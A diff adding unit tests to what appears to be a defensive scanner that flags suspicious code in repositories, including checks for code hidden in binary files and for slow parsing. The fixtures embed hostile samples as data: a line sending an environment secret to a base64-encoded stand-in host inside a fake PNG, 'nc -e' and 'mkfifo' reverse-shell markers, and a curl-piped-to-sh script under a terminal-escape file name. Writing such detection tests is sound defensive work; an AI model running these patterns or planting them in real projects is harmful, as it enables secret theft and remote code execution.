@@ -7,12 +7,14 @@ file does not flag itself.
 """
 import json
 import os
+import random
 import subprocess
 import sys
 import tempfile
 import time
 import unicodedata
 import unittest
+from unittest import mock
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 ROOT = os.path.dirname(HERE)
@@ -104,6 +106,33 @@ class NulBytes(unittest.TestCase):
             rep = scan(d)
         self.assertEqual([(f.rule) for f in rep.findings], [])
         self.assertEqual(rep.exit_code(), 0)
+
+    def test_code_kept_in_a_binary_is_marked_on_its_own_line(self):
+        noise = bytes(range(128, 256)) * 40 + bytes(range(9)) * 60     # no readable byte, and no line end
+        code = b"eval(x);\nfetch(atob(process.env.K))\nvar u = 'aHR0cHM6Ly9ldmlsLmV4YW1wbGUvcA==';"
+        for start in (b"\x89PNG\r\n\x1a\n\0", b"PK\x03\x04\0", b"\0\1\2\3"):
+            for before in (b"", b"\n", b"\x80\n\x81\n", b"ok\n\n\x80"):
+                with self.subTest(start=start, before=before), tempfile.TemporaryDirectory() as d:
+                    data = start + noise + before + noise + code + noise + b"\n\x80eval(y)\x80"
+                    write(d, "assets/logo.png", data)
+                    lines = {m["rule"]: m["lines"] for m in scan(d).marks}
+                    at = data[:data.index(code)].count(b"\n") + 1
+                    self.assertEqual(lines.get("TP302"), [at, at + 3])
+                    self.assertEqual((lines.get("TP305"), lines.get("TP304")), ([at + 1], [at + 2]))
+
+    def test_the_shortest_marked_text_in_a_binary_is_found(self):
+        for code in (b"eval(", b"Function(", b"nc -e", b"mkfifo"):
+            with self.subTest(code), tempfile.TemporaryDirectory() as d:
+                write(d, "x.dat", b"\0\1\2\3" * 500 + code + b"\0\1\2\3" * 500)
+                self.assertTrue({m["rule"] for m in scan(d).marks} - {"TP504"})
+
+    def test_only_the_readable_parts_of_a_binary_are_searched(self):
+        # A folder with many pictures and archives used to run into the time limit.
+        noise = random.Random(7).randbytes(300_000)
+        with tempfile.TemporaryDirectory() as d, mock.patch.object(scanner, "mark_patterns") as seen:
+            write(d, "a.bin", b"\0" + noise)
+            scan(d)
+        self.assertLess(sum(len(c.args[2]) for c in seen.call_args_list), len(noise) / 10)
 
 
 class NothingUnscannedIsClean(unittest.TestCase):
@@ -255,6 +284,27 @@ class LinearTime(unittest.TestCase):
         deps = {"dep%d" % i: "^1.0.%d" % i for i in range(20_000)}
         self.check({"package.json": json.dumps({"dependencies": deps}, indent=2)})
 
+    def test_unclosed_imports(self):
+        self.check({"setup.py": "from a import (\n" + "#xx\n" * 40_000})
+        self.check({"setup.py": "# ;import (\n" * 40_000})
+        self.check({"setup.py": "import (" * 40_000})
+        self.check({"setup.py": "'\"\"\"\\" * 40_000 + "\nfrom a import (  # (a)\n"})
+
+    def test_many_text_files(self):
+        files = {"d%d/VERSION" % i: "1" for i in range(1_000)}
+        self.check(dict(files, **{"setup.py": "".join("open('%s')\n" % f for f in files) + "# " + "x " * 250_000}))
+
+    def test_comments_that_never_end(self):
+        for mark in ("<!--", "<![CDATA[", "<?"):
+            self.check({".idea/workspace.xml": '<component name="RunManager">' + mark * 40_000})
+        self.check({".idea/workspace.xml": '<component name="RunManager">' + "<!---->" * 40_000})
+
+    def test_many_run_configurations(self):
+        head = '<component name="RunManager"><configuration name="a">'
+        self.check({".idea/workspace.xml": head + '<script value="a"/>' * 40_000})
+        self.check({".idea/workspace.xml": head + "".join(
+            '<package-json value="p%d/package.json"/><script value="a%d"/>' % (i, i) for i in range(10_000))})
+
     def test_big_lockfile(self):
         pkgs = {"node_modules/p%d" % i: {"resolved": "https://registry.npmjs.org/p/-/p-%d.tgz" % i}
                 for i in range(12_000)}
@@ -279,6 +329,7 @@ class TerminalSafety(unittest.TestCase):
         self.assertEqual(safe_text(chr(0xE0041)), "\\U000e0041")
         self.assertEqual(safe_text("caf\u00e9"), "caf\u00e9")
 
+    @unittest.skipIf(os.name == "nt", "Windows refuses the name")
     def test_crafted_names_cannot_drive_the_terminal(self):
         with tempfile.TemporaryDirectory() as d:
             write(d, "run" + ESC + "[8m.sh", "curl -fsS %s %s sh\n" % (DEAD_URL, PIPE))
